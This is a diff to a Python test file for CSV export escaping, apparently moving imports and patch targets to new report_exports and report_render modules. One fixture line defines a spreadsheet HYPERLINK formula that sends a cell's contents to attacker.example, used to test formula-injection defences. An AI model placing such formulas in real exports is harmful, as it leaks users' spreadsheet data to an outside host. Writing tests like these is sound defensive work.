@@ -10,8 +10,10 @@ from io import StringIO
 
 import pytest
 
-from auditex import reporting
-from auditex.reporting import _render_csv, _with_temporary_key_notice, csv_safe_cell
+from auditex import report_exports, report_render
+from auditex.report_exports import _render_csv
+from auditex.report_render import _with_temporary_key_notice
+from auditex.reporting import csv_safe_cell
 
 HYPERLINK = '=HYPERLINK("http://attacker.example/?d="&A1,"Click")'
 
@@ -94,14 +96,14 @@ def test_structured_cells_stay_json():
 
 
 def test_action_plan_notice_row_goes_through_the_helper(monkeypatch):
-    monkeypatch.setattr(reporting, "CSV_ACTION_PLAN_NOTICE", "=notice()")
+    monkeypatch.setattr(report_exports, "CSV_ACTION_PLAN_NOTICE", "=notice()")
     rows = _rows(_render_csv({"action_plan": [_finding()]}))
     assert rows[-1][0] == "row_source"
     assert rows[-1][1] == "'=notice()"
 
 
 def test_pseudonym_notice_row_goes_through_the_helper(monkeypatch):
-    monkeypatch.setattr(reporting, "temporary_key_note", lambda context: "@notice()")
+    monkeypatch.setattr(report_render, "temporary_key_note", lambda context: "@notice()")
     content = _with_temporary_key_notice(_render_csv({"findings": [_finding()]}), "csv", None)
     rows = _rows(content)
     assert rows[-1][0] == "pseudonym_notice"
